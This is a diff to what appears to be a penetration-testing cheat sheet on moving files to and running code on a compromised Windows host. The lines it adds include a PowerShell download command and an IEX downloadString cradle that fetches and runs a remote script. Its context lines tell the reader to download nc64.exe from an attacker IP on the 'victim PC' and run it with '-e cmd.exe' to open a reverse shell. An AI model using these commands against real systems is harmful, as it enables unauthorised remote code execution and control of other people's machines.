@@ -2,12 +2,18 @@
 * For Win7, 2008 and above
 * Support PowerShell
 
-## Method 1
+## Method 1 - Single command
+Normally use in remote execution
+* `powershell.exe (New-Object System.Net.WebClient).DownloadFile("https://example.com/archive.zip", "C:\Windows\Temp\archive.zip")`
+* `powershell.exe "IEX(New-Object Net.WebClient).downloadString('http:///<script>')"`
+* `powershell full path: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe C:\Windows\Sysnative\WindowsPowerShell\v1.0\powershell.exe`
+
+## Method 2
 ## In Victim PC
 * powershell “wget http://attacker_ip/nc64.exe -OutFile nc64.exe”
 * `nc64.exe attacker-ip <PORT> -e cmd.exe`
 
-## Method 2
+## Method 3
 ### In attacker PC
 To create a file "wget.ps1" in victim PC
 * echo $storageDir = $pwd > wget.ps1
